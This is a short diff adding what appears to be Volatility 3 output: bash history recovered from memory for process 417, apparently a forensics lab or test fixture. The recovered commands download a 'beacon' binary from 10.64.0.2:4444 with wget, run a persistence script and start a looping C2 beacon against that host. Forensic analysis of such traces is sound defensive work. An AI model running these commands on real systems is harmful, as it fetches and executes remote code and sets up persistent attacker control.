@@ -1,0 +1,11 @@
+Volatility 3 Framework 2.28.2
+
+PID	Process	CommandTime	Command
+
+417	bash	2026-12-29 21:56:46.000000 UTC	wget -qO /tmp/beacon http://10.64.0.2:4444/beacon
+417	bash	2026-12-29 21:56:46.000000 UTC	bash /tmp/persistence.sh
+417	bash	2026-12-29 21:56:46.000000 UTC	/opt/beacon/beacon --host 10.64.0.2 --port 4444 --loop --delay 0 --log /var/log/twin-beacon.log &
+417	bash	2026-12-29 21:56:46.000000 UTC	sleep 1000000
+417	bash	2026-12-29 21:56:46.000000 UTC	/opt/beacon/beacon --host 10.64.0.2 --port 4444 --loop --delay 0 --log /var/log/twin-beacon.log &
+417	bash	2026-12-29 21:56:46.000000 UTC	wget -qO /tmp/beacon http://10.64.0.2:4444/beacon
+417	bash	2026-12-29 21:56:46.000000 UTC	bash /tmp/persistence.sh
